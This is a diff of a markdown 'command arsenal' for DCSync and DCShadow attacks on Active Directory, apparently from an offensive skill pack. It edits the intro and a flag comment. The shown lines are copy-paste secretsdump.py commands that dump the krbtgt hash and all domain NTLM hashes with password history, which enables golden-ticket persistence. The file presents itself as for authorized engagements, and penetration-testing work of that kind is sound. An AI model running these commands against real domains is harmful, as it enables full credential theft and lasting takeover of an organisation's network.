@@ -1,6 +1,6 @@
 # DCSync / DCShadow Command Arsenal — `godmode-dcsync-dcshadow`
 
-Exhaustive, copy-paste command set for authorized AD engagements. DCSync of krbtgt enables golden-ticket persistence; DCShadow writes directly into the directory — pull the minimum, revert DCShadow precisely, coordinate krbtgt handling with the client. `SKILL.md` carries the methodology.
+Full copy-paste command set for authorized AD engagements. DCSync of krbtgt enables golden-ticket persistence; DCShadow writes directly into the directory — pull the minimum, revert DCShadow precisely, coordinate krbtgt handling with the client. `SKILL.md` carries the methodology.
 
 Replace `domain.local`, `DC_IP`, `dc.domain.local`, `admin`, `attacker`, `pass`, NTLM hashes, SIDs as needed.
 
@@ -59,7 +59,8 @@ secretsdump.py -hashes :<NTLM> 'domain.local/admin'@DC_IP -just-dc-user krbtgt
 secretsdump.py -k -no-pass 'domain.local/admin'@dc.domain.local -just-dc
 # Include password history + last-set + reversible-cleartext where present
 secretsdump.py 'domain.local/admin:Password!'@DC_IP -just-dc -history -pwd-last-set
-# Only the NTDS (skip LSA/SAM)
+# NTLM hashes only from NTDS (skip the Kerberos AES/DES keys). -just-dc already limits to NTDS
+# and skips LSA/SAM; -just-dc-ntlm additionally drops the Kerberos keys from the output.
 secretsdump.py 'domain.local/admin:Password!'@DC_IP -just-dc-ntlm
 ```
 
